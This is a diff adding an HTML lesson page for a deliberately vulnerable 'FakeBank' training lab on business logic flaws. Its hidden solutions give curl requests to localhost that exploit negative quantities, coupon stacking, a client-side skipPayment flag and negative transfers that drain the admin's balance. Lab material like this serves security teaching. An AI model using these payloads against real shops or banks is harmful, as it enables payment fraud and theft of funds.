@@ -1,0 +1,231 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Lab 4: Business Logic Flaws - FakeBank</title>
+    <link rel="stylesheet" href="/styles.css">
+    <style>
+        .lab-header{background:linear-gradient(135deg,#8b5cf6,#6d28d9);color:#fff;padding:2rem 0;}
+        .exercise{background:#fff;border-radius:10px;padding:2rem;margin:1.5rem 0;box-shadow:0 2px 10px rgba(0,0,0,.08);border-left:4px solid #8b5cf6;}
+        .exercise h3{color:#6d28d9;margin-bottom:.5rem;}.exercise .objective{background:#f5f3ff;padding:1rem;border-radius:6px;margin:1rem 0;}
+        .exercise .hint{background:#fffbeb;padding:1rem;border-radius:6px;margin:1rem 0;border-left:3px solid #f59e0b;display:none;}
+        .exercise .solution{background:#f0fdf4;padding:1rem;border-radius:6px;margin:1rem 0;border-left:3px solid #22c55e;display:none;}
+        .toggle-btn{padding:.4rem .8rem;font-size:.85rem;cursor:pointer;border:1px solid #ddd;border-radius:4px;background:#f9fafb;margin-right:.5rem;}
+        code{background:#1f2937;color:#10b981;padding:.2rem .5rem;border-radius:4px;font-size:.85rem;}
+        pre{background:#1f2937;color:#10b981;padding:1rem;border-radius:6px;overflow-x:auto;margin:1rem 0;}
+        .owasp-ref{display:inline-block;background:#fee2e2;color:#dc2626;padding:.2rem .6rem;border-radius:12px;font-size:.75rem;font-weight:600;margin-bottom:.5rem;}
+        .nav-lab{display:flex;justify-content:space-between;margin:2rem 0;}.nav-lab a{padding:.6rem 1.2rem;background:#2563eb;color:#fff;text-decoration:none;border-radius:6px;}
+        .concept-box{background:#f5f3ff;border-left:4px solid #8b5cf6;padding:1.5rem;border-radius:0 8px 8px 0;margin:1.5rem 0;}
+        .concept-box h3{color:#6d28d9;margin-bottom:.5rem;}
+        .important{background:#fef3c7;border-left:4px solid #f59e0b;padding:1rem;border-radius:0 6px 6px 0;margin:1rem 0;}
+    </style>
+</head>
+<body>
+    <header><nav class="navbar"><div class="container"><div class="logo"><h1>🏦 FakeBank Lab</h1></div>
+        <ul class="nav-links"><li><a href="/lab">← Dashboard</a></li><li><a href="/lab/idor">IDOR</a></li><li><a href="/lab/auth">Auth</a></li><li><a href="/lab/jwt">JWT</a></li><li><a href="/lab/logic" class="active">Logic</a></li><li><a href="/lab/xss">XSS</a></li></ul>
+    </div></nav></header>
+
+    <section class="lab-header"><div class="container">
+        <span class="owasp-ref">OWASP A04:2021 — Insecure Design</span>
+        <h1>🧠 Lab 4: Business Logic Flaws</h1>
+        <p>Logic flaws are bugs in the <em>thinking</em> of an application, not the code. No automated scanner can find these — only a human who understands the business flow.</p>
+    </div></section>
+
+    <main><div class="container">
+
+        <div class="concept-box">
+            <h3>🏪 The Coupon Analogy</h3>
+            <p>A store offers "Buy 1 Get 1 Free." A logic flaw lets you apply that coupon 100 times, getting a balance of <strong>negative $1,000</strong>. The code runs perfectly — the <em>logic</em> is wrong.</p>
+            <p style="margin-top:.5rem;"><strong>Why Manual Testing Matters:</strong> Scanners look for code bugs (SQLi, XSS). Logic flaws require understanding the <em>business process</em>: What should happen? What actually happens? Where's the gap?</p>
+        </div>
+
+        <div class="important">
+            <strong>⚠️ Key Concept:</strong> In a checkout flow with 3 steps (Add to Cart → Add Shipping → Pay), a logic flaw tester asks: Can I skip Step 3? Can I change prices between steps? Can I use negative quantities?
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 4.1: Negative Quantity — Free Money</h3>
+            <span class="owasp-ref">WSTG-BUSL-01</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Add items with NEGATIVE quantities to make the cart total negative, then checkout to credit your account.</div>
+            <ol>
+                <li>View products: items cost $29.99 to $199.99</li>
+                <li>Add a product with quantity <code>-10</code></li>
+                <li>Check the cart total — it should be negative</li>
+                <li>Checkout — your account gets CREDITED!</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol1')">✅ Show Solution</button>
+            <div id="sol1" class="solution">
+                <pre># Add product with negative quantity
+curl -X POST http://localhost:3000/api/v1/cart/add \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","productId":3,"quantity":-10}'
+# Cart total: -$1,999.90
+
+# Checkout — negative total CREDITS the account!
+curl -X POST http://localhost:3000/api/v1/checkout \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","paymentMethod":"card"}'
+# User balance increased by $1,999.90!</pre>
+                <p><strong>Impact:</strong> Infinite money generation. User can credit themselves any amount.</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 4.2: Coupon Reuse — Apply 100 Times</h3>
+            <span class="owasp-ref">WSTG-BUSL-02</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Apply the same coupon multiple times to get an unlimited discount.</div>
+            <ol>
+                <li>Add a real product to cart: <code>{"userId":"4","productId":1,"quantity":1}</code></li>
+                <li>Apply coupon <code>WELCOME50</code> (worth $50 off, max 1 use)</li>
+                <li>Apply it again... and again. Does the server stop you?</li>
+                <li>Try the expired coupon <code>EXPIRED01</code> — does it work?</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol2')">✅ Show Solution</button>
+            <div id="sol2" class="solution">
+                <pre># Add product ($99.99)
+curl -X POST http://localhost:3000/api/v1/cart/add \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","productId":1,"quantity":1}'
+
+# Apply coupon 3 times
+for i in 1 2 3; do
+  curl -X POST http://localhost:3000/api/v1/cart/apply-coupon \
+    -H "Content-Type: application/json" \
+    -d '{"userId":"4","couponCode":"WELCOME50"}'
+done
+# Total goes from $99.99 → $49.99 → -$0.01 → -$50.01
+
+# Expired coupon also works!
+curl -X POST http://localhost:3000/api/v1/cart/apply-coupon \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","couponCode":"EXPIRED01"}'</pre>
+                <p><strong>Vulnerabilities:</strong> No per-user tracking, maxUses not enforced, active status not checked, expired coupons accepted.</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 4.3: Skip Payment Entirely</h3>
+            <span class="owasp-ref">WSTG-BUSL-03</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Complete a purchase without paying by sending a <code>skipPayment</code> parameter.</div>
+            <ol>
+                <li>Add an expensive product to cart</li>
+                <li>Include <code>"skipPayment": true</code> in the checkout request</li>
+                <li>Does the order complete without payment?</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol3')">✅ Show Solution</button>
+            <div id="sol3" class="solution">
+                <pre># Add expensive product
+curl -X POST http://localhost:3000/api/v1/cart/add \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","productId":3,"quantity":5}'
+
+# Checkout with payment skip
+curl -X POST http://localhost:3000/api/v1/checkout \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","skipPayment":true}'
+# Order completed! paymentSkipped: true, paymentMethod: "none"</pre>
+                <p><strong>Impact:</strong> Fraudulent orders. The <code>skipPayment</code> parameter should never be accepted from the client.</p>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 4.4: Negative Transfer — Reverse Steal</h3>
+            <span class="owasp-ref">WSTG-BUSL-01</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Transfer a NEGATIVE amount to steal money from another account.</div>
+            <ol>
+                <li>Check your balance (user 4) and admin's balance (user 1)</li>
+                <li>Transfer <code>-5000</code> FROM your account TO the admin</li>
+                <li>What happens? Who gains money?</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol4')">✅ Show Solution</button>
+            <div id="sol4" class="solution">
+                <pre># Negative transfer
+curl -X POST http://localhost:3000/api/v1/transfer \
+  -H "Content-Type: application/json" \
+  -d '{"fromUserId":4,"toUserId":1,"amount":-5000}'
+
+# Result: 
+# fromUser.balance -= (-5000) → balance INCREASES by 5000!
+# toUser.balance += (-5000) → admin balance DECREASES by 5000!
+# You stole $5,000 from admin by "transferring" a negative amount!</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 4.5: Price Manipulation via Cart</h3>
+            <span class="owasp-ref">WSTG-BUSL-01</span>
+            <div class="objective"><strong>🎯 Objective:</strong> Combine multiple logic flaws to generate maximum profit.</div>
+            <ol>
+                <li>Add product with negative quantity (-100)</li>
+                <li>Apply coupon WELCOME50 three times</li>
+                <li>Checkout with skipPayment</li>
+                <li>Calculate: how much did you "earn"?</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol5')">✅ Show Solution</button>
+            <div id="sol5" class="solution">
+                <pre># Chain all logic flaws together
+# 1. Negative quantity
+curl -X POST http://localhost:3000/api/v1/cart/add \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","productId":3,"quantity":-100}'
+# Subtotal: -$19,999.00
+
+# 2. Stack coupons
+curl -X POST http://localhost:3000/api/v1/cart/apply-coupon \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","couponCode":"WELCOME50"}'
+
+# 3. Checkout
+curl -X POST http://localhost:3000/api/v1/checkout \
+  -H "Content-Type: application/json" \
+  -d '{"userId":"4","skipPayment":true}'
+# Account credited ~$20,000+</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 4.6: Transfer to Self — Balance Duplication</h3>
+            <div class="objective"><strong>🎯 Objective:</strong> Attempt to transfer money to yourself and observe the behavior.</div>
+            <ol>
+                <li>Transfer $500 from user 4 to user 4</li>
+                <li>Does the balance change? Is this a vulnerability?</li>
+                <li>Think about race conditions: what if two transfers execute simultaneously?</li>
+            </ol>
+            <button class="toggle-btn" onclick="toggle(this,'sol6')">✅ Show Solution</button>
+            <div id="sol6" class="solution">
+                <pre># Transfer to self
+curl -X POST http://localhost:3000/api/v1/transfer \
+  -H "Content-Type: application/json" \
+  -d '{"fromUserId":4,"toUserId":4,"amount":500}'
+# Balance: -500 + 500 = net zero. But in concurrent systems,
+# a race condition could cause double-crediting!
+
+# The vulnerability is that self-transfers are allowed at all.</pre>
+            </div>
+        </div>
+
+        <div class="exercise">
+            <h3>Exercise 4.7: Document the Business Flow Attack Chain</h3>
+            <div class="objective"><strong>🎯 Objective:</strong> Create an "Attack Tree" (PTES Threat Modeling) for the FakeBank shopping system.</div>
+            <p><strong>Your Task:</strong> Draw or write out an attack tree that starts with "Goal: Get Free Products" and maps all the paths you discovered:</p>
+            <ol>
+                <li>Path 1: Negative quantity → negative total → account credit</li>
+                <li>Path 2: Coupon stacking → reduce price below zero</li>
+                <li>Path 3: Skip payment parameter</li>
+                <li>Path 4: Negative transfer to fund account</li>
+                <li>Path 5: Combine multiple paths</li>
+            </ol>
+            <p><em>This is what professional pentesters deliver in their reports — not just "I found a bug" but a complete attack narrative.</em></p>
+        </div>
+
+        <div class="nav-lab">
+            <a href="/lab/jwt">← Lab 3: JWT</a>
+            <a href="/lab/xss">Next: XSS & Input Validation →</a>
+        </div>
+    </div></main>
+
+    <footer><div class="container"><p>&copy; 2026 FakeBank Lab. Educational purposes only.</p></div></footer>
+    <script>function toggle(btn,id){const el=document.getElementById(id);el.style.display=el.style.display==='none'||!el.style.display?'block':'none';}</script>
+</body>
+</html>
